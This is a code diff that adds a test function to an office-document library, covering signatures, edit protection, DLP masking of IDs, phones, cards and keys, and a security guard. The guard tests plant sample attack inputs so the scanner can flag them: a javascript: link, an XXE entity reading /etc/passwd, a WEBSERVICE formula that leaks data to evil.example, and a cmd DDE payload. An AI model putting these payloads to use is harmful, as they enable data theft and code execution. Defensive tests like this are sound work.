@@ -2413,8 +2413,83 @@ class DocLayoutGate {
         Check(r.soakStable && r.soakIterations == 12, "endurance soak latency remained stable");
     }
 
+    static void DocumentSecurityAndCompliance() {
+        // 1. 文档数字签名与篡改检测（内存模型 + 导出字节流）
+        DocDocument doc = new DocDocument();
+        doc.AddText("年度财务审计报告");
+        doc.AddText("联系人电话 13812345678，身份证 11010519491231002X，卡号 4532015112830366。");
+        doc.AddText("测试凭据 sk-prod1234567890abcdef 请勿外泄。");
+        OfficeDocSignature sig = OfficeDocSigner.SignDocx(doc, "法务部签章", "corp-secret-2026", "2026-12-19T08:30:00Z");
+        Check(sig.contentHash.Length == 64 && sig.signatureHex.Length == 64, "signature produces 64-hex sha256 seal");
+        SignatureVerifyResult okRes = OfficeDocSigner.VerifyDocx(doc, sig, "corp-secret-2026");
+        SignatureVerifyResult badKey = OfficeDocSigner.VerifyDocx(doc, sig, "wrong-secret");
+        Check(okRes.valid && okRes.reason == "ok" && !badKey.valid && badKey.reason == "invalid_signature_or_key",
+            "signature verifies valid doc and rejects wrong key");
+        ((DocParagraph)doc.blocks[0]).runs[0].text = "年度财务审计报告（已篡改）";
+        SignatureVerifyResult tampered = OfficeDocSigner.VerifyDocx(doc, sig, "corp-secret-2026");
+        Check(!tampered.valid && tampered.reason == "document_content_tampered",
+            "signature detects single-char document tampering");
+
+        // 2. 分级文档保护与可编辑白名单区域
+        OfficeProtectionPolicy policy = new OfficeProtectionPolicy();
+        policy.Lock(OfficeProtectionMode.ReadOnly, "Audit#2026", "salt-01");
+        policy.AllowRegion(1, 1, "reviewer");
+        Check(policy.IsLocked() && !policy.CanPerformAction("edit", 0, "reviewer")
+            && policy.CanPerformAction("edit", 1, "reviewer")
+            && !policy.CanPerformAction("edit", 1, "guest"),
+            "readonly protection enforces editable region and role whitelist");
+        Check(!policy.Unlock("wrong") && policy.IsLocked() && policy.Unlock("Audit#2026") && !policy.IsLocked(),
+            "protection policy password unlock roundtrip");
+        policy.Lock(OfficeProtectionMode.TrackedChangesOnly, "", "salt-02");
+        Check(policy.CanPerformAction("track_edit", 0, "guest") && !policy.CanPerformAction("edit", 0, "guest"),
+            "tracked-changes-only mode blocks untracked direct edit");
+
+        // 3. DLP 敏感数据扫描（GB 11643 身份证 + 手机号 + Luhn 银行卡 + 密钥）与合规水印
+        List<DlpFinding> findings = OfficeDlpScanner.ScanDocx(doc);
+        bool hasId = false; bool hasPhone = false; bool hasCard = false; bool hasKey = false;
+        for (int i = 0; i < findings.Count; i++) {
+            DlpFinding f = findings[i];
+            if (f.category == "cn_id_card" && f.maskedSnippet.Contains("****") && !f.maskedSnippet.Contains("1949")) { hasId = true; }
+            if (f.category == "cn_mobile" && f.maskedSnippet == "138****5678") { hasPhone = true; }
+            if (f.category == "bank_card" && f.maskedSnippet == "4532****0366") { hasCard = true; }
+            if (f.category == "secret_token") { hasKey = true; }
+        }
+        Check(hasId && hasPhone && hasCard && hasKey, "dlp detects and masks id card, mobile, luhn card and api key");
+        Check(!OfficeDlpScanner.IsValidCnIdCard("110105194912310021") && !OfficeDlpScanner.IsValidLuhn("4532015112830365"),
+            "dlp checksum rejects invalid id card and luhn digits");
+        OfficeDlpScanner.ApplyComplianceWatermark(doc, "机密", "张三 (ID:1042)");
+        Check(doc.watermarkText == "机密 · 张三 (ID:1042)" && doc.watermarkColor == "DC2626" && doc.watermarkDiagonal,
+            "compliance watermark sets red diagonal confidential stamp");
+
+        // 4. 宏部件 / 危险外链 / XXE / 表格公式 DDE 注入拦截与一键净化
+        DocParagraph linkP = doc.AddText("");
+        DocRun badLink = linkP.AddRun("点击查看");
+        badLink.hyperlinkUrl = "javascript:alert(1)";
+        DocRun okLink = linkP.AddRun("官网");
+        okLink.hyperlinkUrl = "https://zan.dev";
+        badLink.rawXml = "<!DOCTYPE foo><!ENTITY xxe SYSTEM \"file:///etc/passwd\">";
+        List<SecurityThreat> docThreats = OfficeSecurityGuard.ScanDocx(doc, null);
+        Check(docThreats.Count == 2, "security guard flags unsafe hyperlink and xxe entity");
+        int sanitized = OfficeSecurityGuard.SanitizeUnsafeHyperlinks(doc);
+        Check(sanitized == 1 && badLink.hyperlinkUrl == "" && okLink.hyperlinkUrl == "https://zan.dev",
+            "sanitize removes unsafe hyperlink while preserving https link");
+
+        Workbook wb = new Workbook();
+        Sheet ws = wb.SheetAt(0);
+        if (ws != null) {
+            ws.SetFormulaCore(0, 0, "WEBSERVICE(\"http://evil.example/leak\")");
+            ws.SetCellText(1, 0, "=cmd|' /C calc'!A0");
+            ws.SetCellText(2, 0, "正常业务文本");
+            List<SecurityThreat> wbThreats = OfficeSecurityGuard.ScanWorkbook(wb);
+            Check(wbThreats.Count == 2, "workbook guard flags webservice formula and dde payload");
+        } else {
+            Check(false, "missing workbook sheet for security guard");
+        }
+    }
+
     static int Main() {
         try {
+            DocumentSecurityAndCompliance();
             LargeDocAndEndurancePerfBaseline();
             CrossFormatConversionAndCharts();
             ChineseSegmentationAndAdvancedTableEdit();
